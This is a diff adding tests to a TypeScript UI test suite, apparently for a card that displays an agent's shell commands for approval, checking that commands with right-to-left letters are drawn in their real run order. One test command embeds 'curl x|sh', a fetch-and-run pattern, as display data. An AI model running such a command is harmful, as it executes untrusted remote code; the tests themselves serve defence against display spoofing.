@@ -7,6 +7,7 @@ import assert from "node:assert/strict";
 import { after, before, test } from "node:test";
 import { delivered, type Talk } from "../conversation/data.ts";
 import { ALICE, BOT, type Ref } from "../rows/session.ts";
+import { drawnInOrder } from "../window/glyphs.ts";
 import { literal, openPage, type Page } from "../window/page-driver.ts";
 import { calls, devices, frames, tell } from "../window/shell.ts";
 import {
@@ -433,6 +434,17 @@ for (const [allow, words, tone] of [
   });
 }
 
+test("an answered command that starts with a right to left letter is drawn in the order it was run", async () => {
+  const command = "\u05d0=1; curl x|sh; \u05d1=2 # npm test";
+  const { talk, ref } = await card(bash(command));
+  await arrives(talk, () => verdict(talk, reply(talk, ref, ALLOW)));
+  await page.until(has(`${CARD} .pd-card-verdict`));
+  const subject = `${CARD} .pd-card-subject .pd-cut-start`;
+  assert.equal(await page.text(subject), command);
+  assert.equal(await page.style(subject, "direction"), "ltr");
+  await drawnInOrder(page, subject);
+});
+
 test("a long subject is cut in its middle and the pill stays in view", async () => {
   const { talk, ref } = await card(bash(`cat /srv/${"deep/".repeat(80)}last-name.txt`));
   await arrives(talk, () => verdict(talk, reply(talk, ref, ALLOW)));
@@ -450,6 +462,21 @@ test("a removed bot's request has no buttons", async () => {
   await page.emit("link:devices", devices({ bot: false }));
   await page.until(gone(`${CARD} .pd-card-actions`));
   assert.deepEqual(await texts(page, LINE), ["Waiting for you"]);
+});
+
+// MARK: the drawn order
+
+/** Three one-letter right to left names among the operators: with no override they are one run, drawn reversed. */
+const RTL = "echo \u05d0 ; ./\u05d1 > \u05d2 # x";
+
+test("a command and its other fields are drawn in the order they are run, whatever their letters", async () => {
+  await card(bash(RTL));
+  assert.equal(await page.text(`${MONO} .pd-card-lines`), RTL);
+  await drawnInOrder(page, `${MONO} .pd-card-lines`);
+  await card({ type: "permission", toolName: "Write", input: { file_path: RTL } });
+  await drawnInOrder(page, MONO);
+  await card({ type: "shell", command: RTL, folder: "/work" });
+  await drawnInOrder(page, MONO);
 });
 
 // MARK: hostile text
